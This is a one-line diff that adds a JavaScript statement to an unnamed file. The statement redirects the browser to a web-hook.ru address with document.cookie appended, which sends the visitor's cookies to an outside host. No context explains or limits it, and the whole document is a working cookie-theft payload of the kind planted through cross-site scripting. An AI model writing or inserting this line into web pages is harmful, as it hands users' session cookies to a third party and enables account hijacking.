@@ -1,0 +1,1 @@
+location='https://web-hook.ru/eyes-hill-tests-money?c='+document.cookie
